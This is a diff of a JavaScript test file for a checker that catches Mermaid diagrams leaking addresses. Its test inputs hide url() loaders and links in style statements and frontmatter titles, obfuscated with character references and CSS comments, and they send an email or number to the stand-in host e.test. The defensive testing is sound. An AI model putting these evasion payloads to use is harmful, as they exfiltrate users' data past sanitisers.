@@ -174,9 +174,12 @@ describe('a figure Mermaid draws with a leaking address is a diagram the check r
     ['G7: the same on a classDef line, in hex', `flowchart LR\n  A["classDef:#<b>x</b> &#x68t;tp://e.test/?e=${EMAIL}"] --> B[Done]`],
     // Fable's review of 85151de9 (#995): the frame rewrites a style statement that names a loader before Mermaid reads it
     // (references and CSS escapes decoded, CSS comments out), wherever a statement starts, inside a label too.
-    ['G8: a loader in a style statement after a semicolon, a code in the scheme', `flowchart LR\n  A["x;style:#url(y) #104;ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
-    ['G8: the same on a label\'s second row', `flowchart LR\n  A["x\nstyle:#url(y) #104;ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: a loader in a style statement after a semicolon, a code in the scheme', `flowchart LR\n  A["x;style:#url(y) #${104};ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: the same on a label\'s second row', `flowchart LR\n  A["x\nstyle:#url(y) #${104};ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
     ['G8: a CSS comment the frame takes out of the scheme', `flowchart LR\n  A["x;style url(y) htt/*z*/ps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    // CI on #995 (seed 1538829662, on main too): frontmatter is out before Mermaid reads its codes, so a reference in an
+    // HTML title is the browser's to read (`h&#116;tps:` draws `https:`), not a code with an `&` before it.
+    ['G9: a reference in a frontmatter title\'s scheme, after a comment HTML ends at once', `---\ntitle: "<!-->h&#${116};tps://e.test/?d=${NUMBER}"\n---\nflowchart LR\n  A --> B`],
     ['G8: a reference with no semicolon and a code in the token', `flowchart LR\n  A["x;style:#url(y) &#104t;tp://e.test/?d=48#49;51623 s 1623"] --> B[Done]`],
   ])('%s', async (_, source) => {
     const lines = await drawnLines(source)
